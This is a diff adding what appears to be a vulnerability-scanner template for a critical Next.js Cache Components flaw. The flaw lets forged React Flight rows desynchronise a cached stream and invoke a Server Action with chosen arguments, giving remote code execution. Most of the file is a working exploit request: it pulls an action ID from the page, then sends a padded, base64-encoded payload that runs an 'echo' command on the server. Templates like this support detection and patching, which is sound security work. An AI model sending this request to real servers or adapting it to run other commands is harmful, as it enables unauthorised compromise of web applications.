@@ -1,0 +1,63 @@
+id: ghsa-673q-mjm6-r5xr
+
+info:
+  name: Next.js Cache Components `use cache` typed-array Flight desync to Server Action RCE
+  author: oneday
+  severity: critical
+  description: |
+    Next.js 16.0.0 - 16.4.0 with App Router Cache Components bundles a React
+    Server Components runtime that mis-frames multiple typed-array views over
+    one shared ArrayBuffer. A `use cache` function returning such views stores
+    a cached Flight stream whose second view is written with its length header
+    but no payload; when the stream is decoded the parser over-reads the
+    declared length into caller-supplied bytes and resumes parsing there.
+    Forged Flight rows turn the cached value into a thenable whose `then` is a
+    real Server Action, invoking it with attacker-chosen arguments. This
+    template runs a harmless `echo` of a random marker through the invoked
+    Server Action and matches the marker in the rendered response.
+  reference:
+    - https://github.com/vercel/next.js/security/advisories/GHSA-673q-mjm6-r5xr
+    - https://github.com/vercel/next.js/commit/a4cea6aec5da89d116b8960e113189cf51745d2f
+    - https://github.com/briskets/CVE-2026-126187-poc
+  classification:
+    cve-id: CVE-2026-126187
+    cwe-id: CWE-502
+    cvss-score: 9.5
+    cvss-metrics: "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:H/VA:H/SC:H/SI:H/SA:N"
+  metadata:
+    vendor: vercel
+    product: next.js
+    verified: true
+  tags: cve,cve2026,nextjs,rce,deserialization,use-cache,oneday
+
+variables:
+  marker: "{{randstr}}"
+  nl: "\n"
+
+http:
+  - raw:
+      - |
+        GET / HTTP/1.1
+        Host: {{Hostname}}
+      - |
+        GET /?annotation={{url_encode(base64(concat(repeat('F', 8184), "6:[\"echo ", marker, "\"]", nl, "5:{\"id\":\"", action_id, "\",\"bound\":\"$@6\"}", nl, "4:{\"then\":\"$h5\"}", nl)))}} HTTP/1.1
+        Host: {{Hostname}}
+
+    extractors:
+      - type: regex
+        name: action_id
+        part: body
+        group: 1
+        internal: true
+        regex:
+          - '\$ACTION_ID_([0-9a-fA-F]{40,})'
+
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - "{{marker}}"
+    matchers-condition: and
